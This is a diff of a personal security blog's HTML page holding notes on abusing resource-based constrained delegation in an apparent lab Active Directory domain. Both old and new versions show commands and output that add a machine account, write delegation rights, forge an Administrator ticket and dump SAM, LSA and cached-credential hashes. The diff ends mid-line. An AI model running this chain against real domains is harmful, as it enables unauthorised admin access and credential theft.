@@ -1,24 +1,24 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>Abusing Resource-Based Constrained Delegation · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/RBCD-Notes/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
   <link rel="icon" href="/img/cat-icon.png">
   <link rel="alternate" type="application/atom+xml" title="serioton" href="/atom.xml">
   
-  <meta name="description" content="Notes on how to abuse Resource-Based Constrained Delegation (RBCD) and SPN-less RBCD from linux">
+  <meta name="description" content="Notes on how to abuse Resource-Based Constrained Delegation (RBCD) and SPN-less RBCD from Linux">
 <meta property="og:type" content="article">
 <meta property="og:title" content="Abusing Resource-Based Constrained Delegation">
 <meta property="og:url" content="https://seriotonctf.github.io/RBCD-Notes/">
 <meta property="og:site_name" content="serioton">
-<meta property="og:description" content="Notes on how to abuse Resource-Based Constrained Delegation (RBCD) and SPN-less RBCD from linux">
+<meta property="og:description" content="Notes on how to abuse Resource-Based Constrained Delegation (RBCD) and SPN-less RBCD from Linux">
 <meta property="og:locale" content="en_US">
 <meta property="og:image" content="https://seriotonctf.github.io/img/thumbnails/rbcd-notes-flat.png">
 <meta property="article:published_time" content="2024-07-24T16:33:01.000Z">
@@ -32,33 +32,28 @@
 <meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/rbcd-notes-flat.png">
   
 
-<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"Abusing Resource-Based Constrained Delegation","description":"Notes on how to abuse Resource-Based Constrained Delegation (RBCD) and SPN-less RBCD from linux","url":"https://seriotonctf.github.io/RBCD-Notes/","mainEntityOfPage":"https://seriotonctf.github.io/RBCD-Notes/","datePublished":"2024-07-24T16:33:01.000Z","dateModified":"2025-06-09T16:39:13.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/rbcd-notes-flat.svg","keywords":"active directory, rbcd, delegation, spn-less rbcd"}</script>
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"Abusing Resource-Based Constrained Delegation","description":"Notes on how to abuse Resource-Based Constrained Delegation (RBCD) and SPN-less RBCD from Linux","url":"https://seriotonctf.github.io/RBCD-Notes/","mainEntityOfPage":"https://seriotonctf.github.io/RBCD-Notes/","datePublished":"2024-07-24T16:33:01.000Z","dateModified":"2025-06-09T16:39:13.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/rbcd-notes-flat.svg","keywords":"active directory, rbcd, delegation, spn-less rbcd"}</script>
 
   <script>
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -67,45 +62,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -113,10 +88,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -131,78 +104,143 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 201">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#b4306f;--cat-d:#f28bbd" href="/categories/notes/">notes</a>
-        </nav>
-      
-      <h1 class="post-title">Abusing Resource-Based Constrained Delegation</h1>
-      
-      
+    <h1>Abusing Resource-Based Constrained Delegation</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/notes/">Notes</a></li>
   <li><time datetime="2024-07-24T16:33:01.000Z">Jul 24, 2024</time></li>
-  <li class="meta-updated">Updated <time datetime="2025-06-09T16:39:13.000Z">Jun 9, 2025</time></li>
-  <li>2 min read</li>
-  <li class="meta-words">422 words</li>
+  <li>Updated <time datetime="2025-06-09T16:39:13.000Z">Jun 9, 2025</time></li>
+  <li>1 min read</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>With resource-based constrained delegation (RBCD), the target computer decides who can impersonate users on it. The list is in its <code>msDS-AllowedToActOnBehalfOfOtherIdentity</code> attribute. If we can write to this attribute, we add an account we control and request a ticket to the target as Administrator.</p>
-<h2 id="RBCD"><a href="#RBCD" class="headerlink" title="RBCD"></a>RBCD</h2><h3 id="Enumerate-MachineAccountQuota"><a href="#Enumerate-MachineAccountQuota" class="headerlink" title="Enumerate MachineAccountQuota"></a>Enumerate MachineAccountQuota</h3><p>The account we add needs an SPN, and a new computer account has one. <code>MachineAccountQuota</code> is the number of computers a user can add to the domain, 10 by default.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc ldap DC01.push.vl -u kelly.hill -p &#x27;&lt;REDACTED&gt;&#x27; -M maq</span><br><span class="line is-out">SMB         10.10.217.5     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:push.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">LDAP        10.10.217.5     389    DC01             [+] push.vl\kelly.hill:&lt;REDACTED&gt;</span><br><span class="line is-out">MAQ         10.10.217.5     389    DC01             [*] Getting the MachineAccountQuota</span><br><span class="line is-out">MAQ         10.10.217.5     389    DC01             MachineAccountQuota: 10</span><br></pre></td></tr></table></div></figure>
-<h3 id="Create-a-new-machine-account"><a href="#Create-a-new-machine-account" class="headerlink" title="Create a new machine account"></a>Create a new machine account</h3><p>Create the computer account with a password we know.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>addcomputer.py -computer-name &#x27;MEOW$&#x27; -computer-pass &#x27;Summer2024!&#x27; -dc-host push.vl -domain-netbios push.vl push.vl/kelly.hill:&#x27;&lt;REDACTED&gt;&#x27;</span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Successfully added machine account MEOW$ with password Summer2024!.</span><br></pre></td></tr></table></div></figure>
-<h3 id="Read-the-msDS-AllowedToActOnBehalfOfOtherIdentity-attribute"><a href="#Read-the-msDS-AllowedToActOnBehalfOfOtherIdentity-attribute" class="headerlink" title="Read the msDS-AllowedToActOnBehalfOfOtherIdentity attribute"></a>Read the msDS-AllowedToActOnBehalfOfOtherIdentity attribute</h3><p>Check if the attribute already has a value, so we know what to restore after.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>rbcd.py -delegate-to &#x27;MS01$&#x27; -dc-ip 10.10.217.5 -action &#x27;read&#x27; &#x27;push.vl/kelly.hill:&lt;REDACTED&gt;&#x27;</span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty</span><br></pre></td></tr></table></div></figure>
-<h3 id="Write-the-attribute"><a href="#Write-the-attribute" class="headerlink" title="Write the attribute"></a>Write the attribute</h3><p>Allow <code class="nb">MEOW$</code> to impersonate users on <code class="nb">MS01$</code>. In this example <code class="nb">kelly.hill</code> can write to <code class="nb">MS01$</code>.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>rbcd.py -delegate-from &#x27;MEOW$&#x27; -delegate-to &#x27;MS01$&#x27; -dc-ip 10.10.217.5 -action &#x27;write&#x27; &#x27;push.vl/kelly.hill:&lt;REDACTED&gt;&#x27;</span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty</span><br><span class="line is-out">[*] Delegation rights modified successfully!</span><br><span class="line is-out">[*] MEOW$ can now impersonate users on MS01$ via S4U2Proxy</span><br><span class="line is-out">[*] Accounts allowed to act on behalf of other identity:</span><br><span class="line is-out">[*]     MEOW$        (S-1-5-21-1451457175-172047642-1427519037-3602)</span><br></pre></td></tr></table></div></figure>
-<h3 id="Obtain-a-ticket"><a href="#Obtain-a-ticket" class="headerlink" title="Obtain a ticket"></a>Obtain a ticket</h3><p><code class="nb">MEOW$</code> first asks for a ticket to itself as Administrator (S4U2self), then exchanges it for a ticket to <code class="nb">MS01</code> (S4U2proxy). This fails for members of Protected Users and accounts marked as sensitive and cannot be delegated.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>getST.py -spn &#x27;cifs/MS01.push.vl&#x27; -impersonate Administrator -dc-ip 10.10.217.5 &#x27;push.vl/MEOW$:Summer2024!&#x27;</span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation</span><br><span class="line is-out"></span><br><span class="line is-out">[-] CCache file is not found. Skipping...</span><br><span class="line is-out">[*] Getting TGT for user</span><br><span class="line is-out">[*] Impersonating Administrator</span><br><span class="line is-out">[*] 	Requesting S4U2self</span><br><span class="line is-out">[*] 	Requesting S4U2Proxy</span><br><span class="line is-out">[*] Saving ticket in Administrator.ccache</span><br></pre></td></tr></table></div></figure>
-<h3 id="Pass-the-ticket"><a href="#Pass-the-ticket" class="headerlink" title="Pass the ticket"></a>Pass the ticket</h3><p>Set <code class="nb">KRB5CCNAME</code> to the path of the ticket.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>export KRB5CCNAME=Administrator.ccache</span><br></pre></td></tr></table></div></figure>
-<p>We are Administrator on <code class="nb">MS01</code>, so we can dump its hashes.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>secretsdump.py MS01.push.vl -k</span><br><span class="line is-out">Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Service RemoteRegistry is in stopped state</span><br><span class="line is-out">[*] Starting service RemoteRegistry</span><br><span class="line is-out">[*] Target system bootKey: 0x1a2f736cde34f0733b3cc6f7ec68c413</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">...</span><br></pre></td></tr></table></div></figure>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <h2 id="RBCD"><a href="#RBCD" class="headerlink" title="RBCD"></a>RBCD</h2><h3 id="Enumerate-MachineAccountQuota"><a href="#Enumerate-MachineAccountQuota" class="headerlink" title="Enumerate MachineAccountQuota"></a>Enumerate MachineAccountQuota</h3><figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc ldap DC01.push.vl -u kelly.hill -p &#x27;&lt;REDACTED&gt;&#x27; -M maq</span>
+SMB         10.10.217.5     445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:push.vl) (signing:True) (SMBv1:False)
+LDAP        10.10.217.5     389    DC01             [+] push.vl\kelly.hill:&lt;REDACTED&gt;
+MAQ         10.10.217.5     389    DC01             [*] Getting the MachineAccountQuota
+MAQ         10.10.217.5     389    DC01             MachineAccountQuota: 10</pre></div></figure>
+<h3 id="Create-a-new-machine-account"><a href="#Create-a-new-machine-account" class="headerlink" title="Create a new machine account"></a>Create a new machine account</h3><figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>addcomputer.py -computer-name &#x27;MEOW$&#x27; -computer-pass &#x27;Summer2024!&#x27; -dc-host push.vl -domain-netbios push.vl push.vl/kelly.hill:&#x27;&lt;REDACTED&gt;&#x27;</span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Successfully added machine account MEOW$ with password Summer2024!.</pre></div></figure>
+<h3 id="Read-the-msDS-AllowedToActOnBehalfOfOtherIdentity-attribute"><a href="#Read-the-msDS-AllowedToActOnBehalfOfOtherIdentity-attribute" class="headerlink" title="Read the msDS-AllowedToActOnBehalfOfOtherIdentity attribute"></a>Read the msDS-AllowedToActOnBehalfOfOtherIdentity attribute</h3><figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>rbcd.py -delegate-to &#x27;MS01$&#x27; -dc-ip 10.10.217.5 -action &#x27;read&#x27; &#x27;push.vl/kelly.hill:&lt;REDACTED&gt;&#x27;</span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty</pre></div></figure>
+<h3 id="Write-the-attribute"><a href="#Write-the-attribute" class="headerlink" title="Write the attribute"></a>Write the attribute</h3><p><code class="nb">kelly.hill</code> can write to <code class="nb">MS01$</code></p>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>rbcd.py -delegate-from &#x27;MEOW$&#x27; -delegate-to &#x27;MS01$&#x27; -dc-ip 10.10.217.5 -action &#x27;write&#x27; &#x27;push.vl/kelly.hill:&lt;REDACTED&gt;&#x27;</span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty
+[*] Delegation rights modified successfully!
+[*] MEOW$ can now impersonate users on MS01$ via S4U2Proxy
+[*] Accounts allowed to act on behalf of other identity:
+[*]     MEOW$        (S-1-5-21-1451457175-172047642-1427519037-3602)</pre></div></figure>
+<h3 id="Obtain-a-ticket"><a href="#Obtain-a-ticket" class="headerlink" title="Obtain a ticket"></a>Obtain a ticket</h3><p>Does not work for members of Protected Users.</p>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>getST.py -spn &#x27;cifs/MS01.push.vl&#x27; -impersonate Administrator -dc-ip 10.10.217.5 &#x27;push.vl/MEOW$:Summer2024!&#x27;</span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[-] CCache file is not found. Skipping...
+[*] Getting TGT for user
+[*] Impersonating Administrator
+[*] 	Requesting S4U2self
+[*] 	Requesting S4U2Proxy
+[*] Saving ticket in Administrator.ccache</pre></div></figure>
+<h3 id="Pass-the-ticket"><a href="#Pass-the-ticket" class="headerlink" title="Pass the ticket"></a>Pass the ticket</h3><figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>export KRB5CCNAME=Administrator.ccache</span></pre></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>secretsdump.py MS01.push.vl -k</span>
+Impacket v0.10.0 - Copyright 2022 SecureAuth Corporation
+
+[*] Service RemoteRegistry is in stopped state
+[*] Starting service RemoteRegistry
+[*] Target system bootKey: 0x1a2f736cde34f0733b3cc6f7ec68c413
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+...</pre></div></figure>
 <h3 id="Using-NetExec"><a href="#Using-NetExec" class="headerlink" title="Using NetExec"></a>Using NetExec</h3><p>Or, we can use the netexec <code class="nb">--delegate</code> flag to automate the steps</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb 10.10.217.5 -u meow$ -p &#x27;Summer2024!&#x27; --delegate Administrator --lsa --sam</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             [*] Windows Server 2022 Build 20348 x64 (name:MS01) (domain:push.vl) (signing:False) (SMBv1:False)</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             [+] push.vl\Administrator through S4U with meow$ (Pwn3d!)</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             [*] Dumping SAM hashes</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             Guest:501:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:&lt;REDCATED&gt;:::</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             [+] Added 4 SAM hashes to the database</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             [+] Dumping LSA secrets</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             PUSH.VL/Administrator:$DCC2$10240#Administrator#3347d36e92ac0b3c7f9c9fff05083e09: (2023-08-31 18:27:31+00:00)</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             PUSH.VL/Kelly.Hill:$DCC2$10240#Kelly.Hill#b084064849c9a1acba2fd9d4e60d6029: (2023-09-02 11:17:04+00:00)</span><br><span class="line is-out">SMB         10.10.217.5   445    MS01             PUSH.VL/sccadmin:$DCC2$10240#sccadmin#0c59b319594744abea7f2db17a2fa65c: 